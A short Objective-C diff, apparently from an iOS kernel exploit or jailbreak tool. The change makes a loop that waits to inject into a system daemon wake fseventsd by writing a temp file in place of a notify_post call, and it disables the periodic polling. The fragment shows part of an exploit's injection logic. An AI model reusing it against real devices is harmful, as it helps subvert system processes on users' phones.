@@ -2558,11 +2558,19 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int nextPoll = 0;
             while (canInject &&
                    CFAbsoluteTimeGetCurrent() - tWake < 120.0) {
-                notify_post(wakeNames[wakeIndex++ % wakeCount]);
+                // v238 : fseventsd se reveille sur un evenement du systeme
+                // de fichiers.  On cree donc un fichier dans le tmp de
+                // l'app a chaque tour (c'est aussi ce que fait le fork,
+                // qui cree un lien symbolique).
+                NSString *wakePath =
+                    [NSTemporaryDirectory()
+                        stringByAppendingPathComponent:@"w"];
+                [@"x" writeToFile:wakePath atomically:YES
+                          encoding:NSUTF8StringEncoding error:nil];
                 wakePosts++;
                 usleep(250000);
                 double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
-                if (elapsed < (nextPoll + 1) * 60.0) continue;
+                if (elapsed < 200.0) continue;   // plus de sondage
                 nextPoll++;
                 if (nextPoll > 2) break;
                 uint64_t chk = 0;
